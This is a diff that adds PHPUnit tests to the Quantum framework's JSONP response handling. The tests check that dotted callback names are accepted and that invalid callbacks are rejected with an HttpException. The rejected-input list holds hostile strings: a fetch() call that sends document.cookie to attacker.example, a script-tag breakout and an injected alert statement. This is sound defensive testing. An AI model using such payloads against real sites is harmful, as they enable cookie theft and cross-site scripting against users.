@@ -2,6 +2,7 @@
 
 namespace Quantum\Tests\Unit\Http\Traits\Response;
 
+use Quantum\Http\Exceptions\HttpException;
 use Quantum\Tests\Unit\AppTestCase;
 
 class HttpResponseBodyTest extends AppTestCase
@@ -80,6 +81,36 @@ class HttpResponseBodyTest extends AppTestCase
         $this->assertSame($response, $response->jsonp('myfunc'));
 
         $this->assertEquals('myfunc({"firstname":"John","lastname":"Doe"})', $response->getContent());
+    }
+
+    public function testResponseJsonpAcceptsDottedFunctionNames(): void
+    {
+        $response = response();
+
+        $response->jsonp('app.handlers.done_1', ['ok' => true]);
+
+        $this->assertEquals('app.handlers.done_1({"ok":true})', $response->getContent());
+    }
+
+    public function testResponseJsonpRejectsCallbacksThatAreNotFunctionNames(): void
+    {
+        $callbacks = [
+            "fetch('https://attacker.example/?c='+document.cookie)",
+            'cb</script>',
+            'x;alert(1)',
+            "myfunc\n",
+            '1abc',
+            '',
+        ];
+
+        foreach ($callbacks as $callback) {
+            try {
+                response()->jsonp($callback, ['ok' => true]);
+                $this->fail('Accepted the callback ' . json_encode($callback));
+            } catch (HttpException $exception) {
+                $this->assertSame('The JSONP callback is not a valid JavaScript function name', $exception->getMessage());
+            }
+        }
     }
 
     public function testResponseXmlContent(): void
